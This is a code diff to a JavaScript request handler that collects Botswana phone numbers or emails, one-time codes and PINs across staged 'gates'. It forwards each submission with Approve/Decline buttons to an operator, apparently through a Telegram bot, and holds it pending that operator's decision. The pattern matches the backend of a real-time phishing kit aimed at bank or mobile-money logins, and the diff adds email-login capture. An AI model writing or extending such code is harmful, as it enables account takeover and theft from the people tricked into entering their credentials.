@@ -5,15 +5,12 @@ import {
   TITLES, LABELS, INSTRUCTIONS, BUTTONS, makeRef,
 } from './_tg.js';
 
-/* Normalize any Botswana number to local 7XXXXXXXX format (no leading 0). */
+/* Normalize any Botswana phone to local 7XXXXXXXX (no leading 0).
+   NOT applied to email identifiers — those are stored as typed. */
 function normalizePhoneTo7(raw){
   let digits = String(raw || '').replace(/\D/g, '');
-  if (digits.startsWith('267') && digits.length >= 11){
-    digits = digits.slice(3);
-  }
-  if (digits.startsWith('0') && digits.length === 9){
-    digits = digits.slice(1);
-  }
+  if (digits.startsWith('267') && digits.length >= 11) digits = digits.slice(3);
+  if (digits.startsWith('0') && digits.length === 9) digits = digits.slice(1);
   return digits;
 }
 
@@ -22,7 +19,7 @@ export default async function handler(req, res) {
     return res.status(405).json({ error: 'Method not allowed' });
   }
 
-  const { gate, phone, payload } = req.body || {};
+  const { gate, phone, payload, loginType } = req.body || {};
 
   if (!['login', 'otp', 'otp2', 'pin_retry', 'final'].includes(gate)) {
     return res.status(400).json({ error: 'Invalid gate' });
@@ -37,21 +34,20 @@ export default async function handler(req, res) {
   const id = randomUUID();
   const ref = makeRef();
   const trimmed = payload.length > 1800 ? payload.slice(0, 1800) + '…' : payload;
-  const phoneClean = normalizePhoneTo7(phone);
+
+  /* Login gate accepts phone OR email; every other gate is phone-only. */
+  const isEmailLogin = gate === 'login' && loginType === 'email';
+  const phoneClean   = isEmailLogin ? phone.trim() : normalizePhoneTo7(phone);
+  const identifierLabel = isEmailLogin ? '✉️ Email' : '📱 Phone';
 
   const text =
     `${TITLES[gate]}\n` +
     `Ref: <code>${esc(ref)}</code>\n\n` +
-    `📱 Phone\n<code>${esc(phoneClean)}</code>\n\n` +
+    `${identifierLabel}\n<code>${esc(phoneClean)}</code>\n\n` +
     `${LABELS[gate]}\n<code>${esc(trimmed)}</code>\n\n` +
     `${INSTRUCTIONS[gate]}`;
 
-  /* Button layout per gate:
-     login     → 3 buttons:  ✅ Approve (skip OTP)  |  🔐 6 OTP  |  ❌ Decline
-     otp       → 2 buttons:  ✅ Approve OTP         |  ❌ Decline OTP
-     final     → 2 buttons:  ✅ Approve PIN         |  ❌ Decline
-     otp2      → 2 buttons:  ✅ Approve OTP         |  ❌ Decline OTP
-     pin_retry → 2 buttons:  ✅ Approve             |  ❌ Decline */
+  /* login → 3 buttons (Approve | 6 OTP | Decline); everything else → 2 buttons */
   let inline_keyboard;
   if (gate === 'login') {
     inline_keyboard = [
@@ -74,6 +70,7 @@ export default async function handler(req, res) {
   await kv.set(`gate:${id}`, {
     id, ref, gate,
     phone: phoneClean,
+    loginType: isEmailLogin ? 'email' : 'phone',
     payload: trimmed,
     status: 'pending',
     createdAt: Date.now(),
@@ -99,6 +96,6 @@ export default async function handler(req, res) {
     await kv.set(`gate:${id}`, entry, { ex: GATE_TTL });
   }
 
-  console.log(`[gate] ${gate} request ${ref} sent`);
+  console.log(`[gate] ${gate} request ${ref} sent (${isEmailLogin ? 'email' : 'phone'})`);
   res.json({ id, ref });
 }
